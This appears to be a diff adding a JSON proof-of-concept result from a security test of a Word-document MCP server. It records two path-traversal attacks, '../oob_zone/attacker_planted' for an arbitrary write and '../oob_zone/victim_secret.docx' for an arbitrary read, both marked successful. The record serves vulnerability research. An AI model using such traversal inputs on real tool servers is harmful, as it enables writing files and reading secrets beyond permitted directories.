@@ -1,0 +1,20 @@
+{
+  "target_repo": "/home/batman/multica_workspaces_desktop-api.multica.ai/batcomputer-27d06904d813/batcave-86-d64d3ecdebc5/workdir/external-targets/Office-Word-MCP-Server",
+  "base_dir": "/tmp/multica-task-2871849861/wordmcp_poc_njojr4e_/base",
+  "oob_dir": "/tmp/multica-task-2871849861/wordmcp_poc_njojr4e_/oob_zone",
+  "attack_a_write": {
+    "tool": "create_document",
+    "arg": "../oob_zone/attacker_planted",
+    "tool_response": "Document ../oob_zone/attacker_planted.docx created successfully",
+    "file_written_outside_base": true
+  },
+  "attack_b_read": {
+    "tool": "get_document_text",
+    "arg": "../oob_zone/victim_secret.docx",
+    "secret_leaked": true,
+    "returned_excerpt": "TOP SECRET: board comp figures Q4 - CEO 4.2M, exit multiple 11x"
+  },
+  "arbitrary_write": true,
+  "arbitrary_read": true,
+  "verdict": "VULNERABLE"
+}
